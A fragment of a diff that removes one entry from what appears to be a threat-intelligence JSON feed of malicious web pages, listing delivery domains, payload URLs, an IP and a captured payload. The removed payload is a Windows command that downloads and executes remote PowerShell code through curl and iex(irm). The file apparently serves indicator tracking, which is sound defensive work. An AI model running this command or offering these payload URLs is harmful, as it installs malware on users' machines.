@@ -7031,32 +7031,5 @@
     ],
     "ReportId": "cmxgk5yf900090omlg9xs2yq4",
     "ScannedAt": "2026-12-09T20:05:55.628000+00:00"
-  },
-  {
-    "UrlDomain": "newviraltips.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "IP": [
-      "172.67.162.143"
-    ],
-    "Related": [
-      {
-        "Value": "ehoieaeetoold.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "ReportId": "cmxgj1w3o071r0omlfclbphpf",
-    "ScannedAt": "2026-12-09T19:34:46.727000+00:00"
   }
 ]
